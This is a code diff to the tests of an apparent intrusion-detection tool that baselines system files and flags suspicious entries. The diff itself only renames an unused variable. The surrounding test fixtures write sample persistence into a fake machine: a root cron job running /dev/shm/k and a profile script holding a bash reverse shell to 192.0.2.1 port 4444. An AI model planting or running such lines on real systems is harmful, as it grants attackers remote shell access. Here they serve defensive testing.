@@ -122,7 +122,7 @@ def test_mentions_comments_and_settings_are_not_signs(category, path, text):
 
 
 def test_a_baseline_on_a_compromised_machine_says_so(machine):
-    root, home, options, manifest = machine
+    root, _home, options, manifest = machine
     clean = pw.baseline(manifest, **options)
     assert clean["suspicious"] == [] and "note" not in clean
     for category, path, text, _ in SIGNED:
@@ -147,7 +147,7 @@ def test_a_baseline_on_a_compromised_machine_says_so(machine):
 
 
 def test_a_new_entry_with_a_sign_is_raised(machine):
-    root, home, options, manifest = machine
+    root, _home, options, manifest = machine
     pw.baseline(manifest, **options)
     put(root / "etc/cron.d/placeholder", "* * * * * root /dev/shm/k\n")
     put(root / "etc/profile.d/placeholder.sh", "sh -i >& /dev/tcp/192.0.2.1/4444 0>&1\n")
@@ -163,7 +163,7 @@ def test_a_new_entry_with_a_sign_is_raised(machine):
 
 
 def test_a_baseline_from_before_signs_lists_them_until_accepted(machine):
-    root, home, options, manifest = machine
+    root, _home, options, manifest = machine
     put(root / "etc/cron.d/placeholder", "* * * * * root /dev/shm/k\n")
     pw.baseline(manifest, **options)
     old = json.loads(manifest.read_text())
@@ -180,7 +180,7 @@ def test_a_baseline_from_before_signs_lists_them_until_accepted(machine):
 
 
 def test_the_command_line_exits_1_when_an_entry_has_a_sign(machine, monkeypatch, capsys):
-    root, home, options, manifest = machine
+    root, _home, options, manifest = machine
     for name in ("baseline", "scan", "check", "accept"):
         real = getattr(pw, name)
         monkeypatch.setattr(pw, name, lambda *a, _real=real, **kw: _real(*a, **{**kw, **options}))
